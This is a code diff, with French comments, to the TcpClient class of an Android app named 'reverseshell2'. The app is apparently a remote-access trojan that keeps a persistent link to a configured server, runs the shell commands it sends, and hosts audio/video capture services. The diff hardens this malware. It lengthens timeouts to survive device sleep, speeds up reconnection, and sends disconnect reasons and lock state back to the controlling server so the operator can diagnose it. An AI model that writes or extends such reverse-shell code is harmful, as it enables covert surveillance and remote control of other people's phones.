@@ -3,11 +3,13 @@ package com.example.reverseshell2;
 import android.app.Activity;
 import android.content.Context;
 import android.content.Intent;
+import android.content.SharedPreferences;
 import android.net.ConnectivityManager;
 import android.net.Network;
 import android.net.NetworkCapabilities;
 import android.net.NetworkRequest;
 import android.os.Build;
+import android.os.PowerManager;
 import android.util.Log;
 
 
@@ -53,8 +55,9 @@ public class TcpClient extends Thread {
     private static final long RECONNECT_JITTER_MS = 2000;
     private static final int MAX_RECONNECT_ATTEMPTS_FOR_BACKOFF = 5;
     // [FIX] timeout de lecture : le serveur envoie un ping toutes les 30s,
-    // si rien n'arrive pendant 90s la liaison est consideree morte.
-    private static final int READ_TIMEOUT_MS = 90000;
+    // si rien n'arrive pendant 180s (6 pings) la liaison est consideree morte.
+    // Marge augmentee (90s -> 180s) pour absorber les reveils CPU/Doze lents.
+    private static final int READ_TIMEOUT_MS = 180000;
     // [FIX] commandes shell : executees hors du thread lecteur (le thread lecteur
     // doit toujours pouvoir lire les pings et les commandes suivantes) avec un
     // timeout pour ne jamais bloquer indefiniment sur une commande interactive.
@@ -85,6 +88,13 @@ public class TcpClient extends Thread {
             });
     // Reference vers le client courant pour les services (audio/video) du meme process.
     private static volatile TcpClient CURRENT = null;
+    // [DIAG] etat des verrous du service, remonte au serveur dans le hello suivant.
+    public static volatile String serviceLocks = "cpu=? wifi=?";
+    private static final String DIAG_PREFS = "ebola_diag";
+    private volatile String closeReason = "";
+    // [DIAG] true si le dernier essai s'est vu refuser par hello-nack (doublon
+    // cote serveur) : on reessaie vite au lieu d'allonger le backoff.
+    private volatile boolean nackSeen = false;
 
     private final Context context;
     private final Activity activity;
@@ -150,17 +160,29 @@ public class TcpClient extends Thread {
         registerNetworkWatcher();
         try {
             while (running) {
+                closeReason = "";
                 try {
                     connectAndLoop();
                 } catch (Throwable e) {
                     // [FIX] Throwable (pas seulement Exception) : le thread de reconnexion
                     // ne doit jamais mourir silencieusement et laisser le service croire
                     // que le client tourne encore.
+                    if (closeReason.isEmpty()) {
+                        markClose("connect:" + e.getClass().getSimpleName());
+                    }
                     Log.e(TAG, "Connexion perdue vers " + config.IP + ":" + config.port + ": " + e);
+                }
+                // [DIAG] si une session authentifiee vient de tomber, on persiste la
+                // raison : elle sera envoyee au serveur dans le prochain hello.
+                if (handshakeDone) {
+                    recordDisconnect(closeReason.isEmpty() ? "inconnu" : closeReason);
                 }
                 // [FIX] si le handshake avait ete confirme pendant cette connexion,
                 // on reinitialise le backoff (la prochaine reconnexion repart a 3s).
-                if (handshakeDone) {
+                // [DIAG] Cas hello-nack (session precedente encore vue active cote
+                // serveur) : on reessaie aussi rapidement, car la session zombie
+                // expire apres RECONNECT_GRACE cote serveur.
+                if (handshakeDone || nackSeen) {
                     attempt = 0;
                 }
                 if (running) {
@@ -211,6 +233,7 @@ public class TcpClient extends Thread {
                     }
                     if (socketNetworkLost && isConnected()) {
                         Log.d(TAG, "Reseau de la socket perdu -> reconnexion");
+                        markClose("reseau_perdu");
                         wakeReconnect = true;
                         closeQuietly();
                     } else {
@@ -276,6 +299,7 @@ public class TcpClient extends Thread {
     public void stopClient() {
         running = false;
         shellMode = false;
+        markClose("stop_client");
         wakeReconnect = true;
         closeQuietly();
     }
@@ -288,6 +312,7 @@ public class TcpClient extends Thread {
         // et d'un handshake non confirme.
         sessionId = "";
         handshakeDone = false;
+        nackSeen = false;
 
         try {
             Socket s = new Socket();
@@ -331,6 +356,7 @@ public class TcpClient extends Thread {
                 try {
                     JsonFrame.Frame frame = JsonFrame.readFrame(in);
                     if (frame == null) {
+                        markClose("serveur_ferme");
                         Log.d(TAG, "Serveur a ferme la connexion");
                         break;
                     }
@@ -338,12 +364,15 @@ public class TcpClient extends Thread {
                 } catch (SocketTimeoutException e) {
                     // [FIX] aucun octet recu pendant READ_TIMEOUT_MS (heartbeat perdu)
                     // -> liaison consideree morte, on sort pour reconnecter.
+                    markClose("timeout_lecture");
                     Log.w(TAG, "Timeout de lecture (" + READ_TIMEOUT_MS + " ms) : liaison consideree morte");
                     break;
                 } catch (SocketException e) {
+                    markClose("socket:" + e.getClass().getSimpleName() + ":" + e.getMessage());
                     Log.d(TAG, "Socket exception: " + e.getMessage());
                     break;
                 } catch (Exception e) {
+                    markClose("lecture:" + e.getClass().getSimpleName());
                     Log.e(TAG, "Erreur lecture frame", e);
                     break;
                 }
@@ -371,6 +400,11 @@ public class TcpClient extends Thread {
         if (config.TOKEN != null && !config.TOKEN.isEmpty()) {
             totalStr += ",\"token\":\"" + config.TOKEN + "\"";
         }
+        // [DIAG] etat du client joint au hello : le serveur l'affiche a chaque
+        // (re)connexion. Permet d'identifier la cause d'une coupure cote client
+        // (reseau_perdu, serveur_ferme, timeout_lecture, hello_nack, stop_client...)
+        // sans avoir besoin de logcat sur le telephone.
+        totalStr += ",\"diag\":\"" + sanitizeDiag(buildDiag()) + "\"";
         String helloPayload = totalStr + "}";
         if (!JsonFrame.sendText(out, deviceId, "", "hello", "command", helloPayload)) {
             throw new java.io.IOException("envoi hello impossible");
@@ -404,6 +438,8 @@ public class TcpClient extends Thread {
         // fermer la socket pour forcer la boucle de reconnexion sans executer de shell.
         if (action.equalsIgnoreCase("hello-nack")) {
             Log.w(TAG, "hello-nack recu (" + payload + ") -> reconnexion");
+            nackSeen = true;
+            markClose("hello_nack:" + sanitizeDiag(payload));
             closeQuietly();
             return;
         }
@@ -635,6 +671,7 @@ public class TcpClient extends Thread {
                 // [FIX] seule la desinstallation doit couper definitivement la
                 // connexion : on ferme uniquement la session courante, la boucle
                 // de reconnexion infinie se reconnecte automatiquement.
+                markClose("exit_cmd");
                 wakeReconnect = true;
                 closeQuietly();
                 break;
@@ -790,12 +827,14 @@ public class TcpClient extends Thread {
                         // on la ferme pour relancer immediatement la reconnexion
                         // (au lieu d'attendre le timeout de lecture de 90 s).
                         if (stream == out) {
+                            markClose("ecriture_impossible");
                             closeQuietly();
                         }
                     }
                 } catch (Exception e) {
                     Log.e(TAG, "sendResponse error", e);
                     if (stream == out) {
+                        markClose("ecriture_erreur:" + e.getClass().getSimpleName());
                         closeQuietly();
                     }
                 }
@@ -814,6 +853,63 @@ public class TcpClient extends Thread {
         } catch (Exception e) {
             Log.e(TAG, "writeRaw error", e);
         }
+    }
+
+    /* ------------------------------------------------------------------ */
+    /* [DIAG] raison de fermeture, persistee pour le prochain hello        */
+    /* ------------------------------------------------------------------ */
+    /** Memorise la premiere raison de fermeture de la connexion courante. */
+    private void markClose(String reason) {
+        if (closeReason == null || closeReason.isEmpty()) {
+            closeReason = (reason == null || reason.isEmpty()) ? "inconnu" : reason;
+            Log.d(TAG, "Fermeture session: " + closeReason);
+        }
+    }
+
+    /** Persiste la raison de la coupure d'une session authentifiee. */
+    private void recordDisconnect(String reason) {
+        try {
+            context.getSharedPreferences(DIAG_PREFS, Context.MODE_PRIVATE).edit()
+                    .putString("last_close", sanitizeDiag(reason))
+                    .putLong("last_close_at", System.currentTimeMillis())
+                    .apply();
+        } catch (Throwable ignored) {
+        }
+    }
+
+    /** Resume envoye dans le hello : derniere coupure, verrous, cycles du service. */
+    private String buildDiag() {
+        try {
+            SharedPreferences p = context.getSharedPreferences(DIAG_PREFS, Context.MODE_PRIVATE);
+            String lc = p.getString("last_close", "aucun");
+            long at = p.getLong("last_close_at", 0L);
+            long age = at > 0L ? Math.max(0L, (System.currentTimeMillis() - at) / 1000L) : -1L;
+            int creates = p.getInt("svc_creates", 0);
+            int destroys = p.getInt("svc_destroys", 0);
+            return "lastClose=" + lc + " age=" + age + "s locks=" + serviceLocks
+                    + " svc=" + creates + "/" + destroys;
+        } catch (Throwable t) {
+            return "diag_indisponible";
+        }
+    }
+
+    /** Nettoie une chaine pour insertion JSON et limite sa taille. */
+    private static String sanitizeDiag(String s) {
+        if (s == null) {
+            return "";
+        }
+        StringBuilder sb = new StringBuilder(Math.min(s.length(), 160));
+        for (int i = 0; i < s.length() && sb.length() < 160; i++) {
+            char c = s.charAt(i);
+            if (c == '"' || c == '\\' || c == '\n' || c == '\r' || c == '\t') {
+                sb.append(' ');
+            } else if (c >= 0x20 && c < 0x7f) {
+                sb.append(c);
+            } else {
+                sb.append('?');
+            }
+        }
+        return sb.toString().replace(" ", "_");
     }
 
     private synchronized void closeQuietly() {
